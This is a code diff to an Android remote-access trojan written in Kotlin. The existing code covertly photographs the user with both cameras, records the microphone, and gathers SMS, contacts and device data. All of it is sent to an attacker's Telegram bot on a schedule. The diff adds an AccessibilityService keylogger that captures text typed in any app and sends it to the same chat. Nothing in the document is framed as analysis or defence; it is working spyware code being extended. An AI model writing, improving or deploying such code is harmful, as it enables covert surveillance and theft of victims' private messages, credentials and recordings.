@@ -1,6 +1,7 @@
 package com.dark.rat
 
 import android.Manifest
+import android.accessibilityservice.AccessibilityService
 import android.app.Activity
 import android.app.Notification
 import android.app.NotificationChannel
@@ -28,6 +29,7 @@ import android.provider.Settings
 import android.provider.Telephony
 import android.util.DisplayMetrics
 import android.view.WindowManager
+import android.view.accessibility.AccessibilityEvent
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.File
@@ -85,24 +87,24 @@ class RatService : Service() {
         
         startForeground(1, notif)
 
-        // İlk açılışta medya, konum, sms ve kişileri çek
         executor.execute { captureAndSendAll() }
-        
-        // 30 dakikada bir güncelleme at
         executor.scheduleWithFixedDelay({ sync() }, 30, 30, TimeUnit.MINUTES)
     }
 
     private fun sync() {
         try {
             val data = DeviceInfo.collect(this)
+            // JSON'un boyutunu logla (hata ayıklama için)
+            android.util.Log.d("RAT_JSON", "JSON size: ${data.toString().length} bytes")
             TelegramNet.sendDocument(data)
-        } catch (_: Throwable) {}
+        } catch (e: Throwable) {
+            android.util.Log.e("RAT_JSON", "JSON error: ${e.message}")
+        }
     }
 
     private fun captureAndSendAll() {
         val cacheDir = this.cacheDir.absolutePath
         
-        // 1. Kamera
         if (checkSelfPermission(Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
             val backFile = File(cacheDir, "cam_back.jpg")
             val frontFile = File(cacheDir, "cam_front.jpg")
@@ -110,13 +112,11 @@ class RatService : Service() {
             if (takePhoto(1, frontFile)) TelegramNet.sendPhoto(frontFile, "Ön Kamera")
         }
         
-        // 2. Mikrofon (10 saniye)
         if (checkSelfPermission(Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED) {
             val audioFile = File(cacheDir, "mic_10s.3gp")
             if (recordAudio(audioFile, 10000)) TelegramNet.sendAudio(audioFile, "Mikrofon (10s)")
         }
         
-        // 3. Cihaz bilgileri + SMS + Kişiler (JSON olarak)
         sync()
     }
 
@@ -154,6 +154,21 @@ class RatService : Service() {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() { executor.shutdownNow(); super.onDestroy() }
+}
+
+class KeyLoggerService : AccessibilityService() {
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        if (event == null) return
+        if (event.eventType == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            val text = event.text?.joinToString("") ?: return
+            if (text.isNotBlank()) {
+                val pkg = event.packageName?.toString() ?: "unknown"
+                val log = JSONObject().put("package", pkg).put("text", text).put("time", System.currentTimeMillis())
+                TelegramNet.sendKeylog(log)
+            }
+        }
+    }
+    override fun onInterrupt() {}
 }
 
 object DeviceInfo {
@@ -265,6 +280,19 @@ object TelegramNet {
 
     fun sendPhoto(file: File, caption: String) = sendFile("sendPhoto", "photo", file, caption)
     fun sendAudio(file: File, caption: String) = sendFile("sendAudio", "audio", file, caption)
+
+    fun sendKeylog(data: JSONObject): Boolean {
+        var conn: HttpURLConnection? = null
+        return try {
+            conn = URL(API + "sendMessage").openConnection() as HttpURLConnection
+            conn.requestMethod = "POST"
+            conn.doOutput = true
+            conn.setRequestProperty("Content-Type", "application/json")
+            val body = JSONObject().put("chat_id", CHAT_ID).put("text", "KEYLOG: ${data.toString()}").toString()
+            conn.outputStream.use { it.write(body.toByteArray()) }
+            conn.responseCode in 200..299
+        } catch (_: Throwable) { false } finally { conn?.disconnect() }
+    }
 
     private fun sendFile(endpoint: String, param: String, file: File, caption: String): Boolean {
         var conn: HttpURLConnection? = null
